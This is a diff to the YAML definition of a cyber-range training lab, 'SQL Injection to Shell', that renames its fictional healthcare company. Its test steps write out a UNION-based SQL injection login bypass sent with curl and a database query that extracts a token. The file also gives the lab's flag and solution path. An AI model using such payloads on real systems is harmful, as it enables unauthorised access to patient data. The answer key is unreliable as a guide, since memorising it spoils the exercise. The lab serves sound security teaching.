@@ -1,4 +1,4 @@
-title: Vertex Healthcare - SQL Injection to Shell
+title: Trailline - SQL Injection to Shell
 category: web
 difficulty: intermediate
 estimated_time: 60
@@ -20,7 +20,7 @@ learning_concepts:
   - "web application security"
   - "HTTP request and response"
   - "attack surface mapping"
-  - "vertex healthcare - sql injection to shell"
+  - "trailline healthcare - sql injection to shell"
   - "enumerate the web application and discover hidden"
 competency_tags:
   - "web.sql_injection_to_shell"
@@ -52,7 +52,7 @@ owner: "OpenCyberRange Curriculum"
 content_version: "2.5.3"
 reviewed_at: "2026-11-08"
 review_status: "automated static proof; live walkthrough pending"
-description: "Vertex Healthcare runs a patient portal behind a hidden login form. Discover it via robots.txt, exploit a UNION-based SQL injection to bypass authentication, then pivot to the backend database to extract the final assessment token."
+description: "Trailline runs a patient portal behind a hidden login form. Discover it via robots.txt, exploit a UNION-based SQL injection to bypass authentication, then pivot to the backend database to extract the final assessment token."
 
 randomize_ip_offsets: true
 visibility: course
@@ -60,11 +60,11 @@ week: 10
 flag: "OCR{sql1_un10n_3xtr4ct}"
 
 scenario: |
-  Vertex Healthcare is a regional healthcare technology company headquartered in
+  Trailline is a regional healthcare technology company headquartered in
   Denver, Colorado. They provide electronic health record (EHR) integration
   services to over 40 clinics and hospitals across the western United States.
 
-  Your firm, Blackridge Security, has been engaged to perform a web application
+  Your security team has been engaged to perform a web application
   penetration test ahead of their upcoming HIPAA compliance review. Your point
   of contact, Rachel Nguyen (Director of IT Security), shared the following
   brief: "We recently deployed a new patient portal for provider authentication.
@@ -162,7 +162,7 @@ test:
       expect: "/portal/"
 
     - name: "SQL injection bypasses login authentication"
-      command: "curl -s -c /tmp/vtx-jar -d \"username=' UNION SELECT 1,'admin','Adm1n_V3rt3x#','admin@vertex.com'-- -&password=Adm1n_V3rt3x#\" -L http://{target.webapp}/portal/login 2>&1"
+      command: "curl -s -c /tmp/vtx-jar -d \"username=' UNION SELECT 1,'admin','Adm1n_V3rt3x#','admin@trailline.com'-- -&password=Adm1n_V3rt3x#\" -L http://{target.webapp}/portal/login 2>&1"
       expect: "sql1_un10n"
       timeout: 15
 
@@ -171,7 +171,7 @@ test:
       expect: "sql1_un10n"
 
     - name: "MySQL query extracts second token from audit_flags table"
-      command: "mysql -h {target.dbserver} -u {cred.db.user} -p'{cred.db.pass}' vertex_portal -N -e 'SELECT value FROM audit_flags WHERE name=\"assessment\"' 2>&1"
+      command: "mysql -h {target.dbserver} -u {cred.db.user} -p'{cred.db.pass}' trailline_portal -N -e 'SELECT value FROM audit_flags WHERE name=\"assessment\"' 2>&1"
       expect: "3xtr4ct"
       timeout: 20
 
